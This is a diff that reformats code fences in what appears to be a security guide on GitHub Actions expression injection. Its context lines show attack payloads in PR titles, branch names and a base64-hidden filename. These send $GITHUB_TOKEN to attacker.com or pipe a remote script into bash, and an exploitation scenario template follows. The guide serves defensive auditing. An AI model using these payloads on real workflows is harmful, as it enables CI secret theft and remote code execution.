@@ -14,11 +14,13 @@ Expression injection occurs when GitHub Actions `${{ }}` expressions containing 
 ```
 
 If the attacker sets the PR title to:
-```
+
+```text
 "; curl https://attacker.com/$(cat $GITHUB_TOKEN) #
 ```
 
 After expression substitution, the shell sees:
+
 ```bash
 echo "PR Title: "; curl https://attacker.com/$(cat $GITHUB_TOKEN) #"
 ```
@@ -39,7 +41,8 @@ Branch names allow most characters including `$`, `(`, `)`, `{`, `}`, and spaces
 ```
 
 **Attack branch name:**
-```
+
+```text
 dev$({curl,-sSfL,attacker.com/steal}${IFS}|${IFS}bash)
 ```
 
@@ -63,7 +66,8 @@ When workflows iterate over PR-modified files:
 ```
 
 **Attack filename:**
-```
+
+```text
 docs/$(echo${IFS}Y3VybCAtc1NmTCBhdHRhY2tlci5jb20vc3RlYWw=${IFS}|${IFS}base64${IFS}-d${IFS}|${IFS}bash).md
 ```
 
@@ -83,7 +87,8 @@ The most straightforward vector — attacker fully controls PR title and body:
 ```
 
 **Payload in PR title:**
-```
+
+```text
 $(curl -sSfL attacker.com/steal | bash)
 ```
 
@@ -266,7 +271,7 @@ These expressions are **dangerous when used in `run:` blocks** because an attack
 
 ## Exploitation Scenario Template
 
-```
+```text
 ATTACK: Expression Injection via [source]
 ENTRY: Attacker creates [PR/issue/comment] with payload in [field]
 PAYLOAD: [exact string the attacker provides]
